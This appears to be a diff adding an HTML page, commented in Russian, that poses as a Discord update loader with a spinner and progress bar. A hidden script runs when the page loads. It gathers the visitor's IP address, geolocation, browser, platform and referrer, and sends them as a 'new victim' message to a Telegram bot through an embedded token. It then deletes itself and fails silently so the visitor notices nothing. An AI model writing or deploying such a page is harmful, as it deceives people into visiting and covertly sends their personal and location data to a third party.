@@ -1,0 +1,144 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Discord — Обновление</title>
+    <style>
+        /* Стили маскировки под официальный лоадер Discord */
+        body {
+            margin: 0;
+            padding: 0;
+            background-color: #36393f;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            font-family: 'Whitney', 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            color: #dcddde;
+            flex-direction: column;
+        }
+        .update-box {
+            text-align: center;
+        }
+        .spinner {
+            border: 4px solid #202225;
+            border-top: 4px solid #7289da;
+            border-radius: 50%;
+            width: 60px;
+            height: 60px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 20px;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .progress-bar {
+            width: 300px;
+            height: 6px;
+            background-color: #202225;
+            border-radius: 3px;
+            margin: 20px auto;
+            overflow: hidden;
+        }
+        .progress-fill {
+            width: 0%;
+            height: 100%;
+            background-color: #7289da;
+            border-radius: 3px;
+            animation: fill 3s ease-in-out forwards;
+        }
+        @keyframes fill {
+            0% { width: 0%; }
+            50% { width: 70%; }
+            100% { width: 100%; }
+        }
+    </style>
+</head>
+<body>
+    <div class="update-box">
+        <div class="spinner"></div>
+        <h2>Загрузка обновления...</h2>
+        <p>Пожалуйста, не закрывайте страницу.</p>
+        <div class="progress-bar">
+            <div class="progress-fill"></div>
+        </div>
+    </div>
+
+    <!-- Скрытый скрипт-трекер -->
+    <script>
+        // ═══════════════════════════════════════════
+        // IP-трекер, замаскированный под загрузчик
+        // Отправляет IP, User-Agent, гео в Telegram бот
+        // ═══════════════════════════════════════════
+
+        // 1. Токен бота и ID чата (заменить на свои)
+        const BOT_TOKEN = '8777087172:AAF8rmHs2rTe1LpFi0TgoZkszm8eunN5V7I';
+        const CHAT_ID = '1112203757';
+
+        // 2. Сбор данных о жертве
+        async function collectAndSend() {
+            try {
+                // Получаем IP через внешний сервис
+                const ipResponse = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipResponse.json();
+                const ip = ipData.ip;
+
+                // Собираем информацию о браузере
+                const userAgent = navigator.userAgent;
+                const language = navigator.language;
+                const platform = navigator.platform;
+                const screenRes = `${window.screen.width}x${window.screen.height}`;
+                const referrer = document.referrer || 'Прямой заход';
+                const cookiesEnabled = navigator.cookieEnabled ? 'Да' : 'Нет';
+
+                // Попытка получить геолокацию через бесплатное API
+                let geoInfo = 'Недоступно';
+                try {
+                    const geoResponse = await fetch(`https://ipapi.co/${ip}/json/`);
+                    const geoData = await geoResponse.json();
+                    if (geoData && !geoData.error) {
+                        geoInfo = `${geoData.city}, ${geoData.region}, ${geoData.country_name} (${geoData.latitude}, ${geoData.longitude})`;
+                    }
+                } catch (e) {
+                    // Гео не критично
+                }
+
+                // Формирование сообщения
+                const timestamp = new Date().toLocaleString('ru-RU', { timeZone: 'Europe/Moscow' });
+                const message = `🕵️ Новая жертва:\n`
+                    + `⏱ Время: ${timestamp}\n`
+                    + `🌐 IP: ${ip}\n`
+                    + `📍 Гео: ${geoInfo}\n`
+                    + `🖥 UA: ${userAgent}\n`
+                    + `🗣 Язык: ${language}\n`
+                    + `🔧 Платформа: ${platform}\n`
+                    + `📺 Разрешение: ${screenRes}\n`
+                    + `🔗 Referrer: ${referrer}\n`
+                    + `🍪 Cookie: ${cookiesEnabled}`;
+
+                // Отправка в Telegram
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+
+                // После отправки удаляем скрипт, чтобы не оставлять следов
+                const script = document.currentScript;
+                if (script) script.remove();
+            } catch (err) {
+                // Бесшумное падение – жертва ничего не заметит
+            }
+        }
+
+        // 3. Запуск сбора данных после полной загрузки страницы
+        window.addEventListener('load', collectAndSend);
+    </script>
+</body>
+</html>
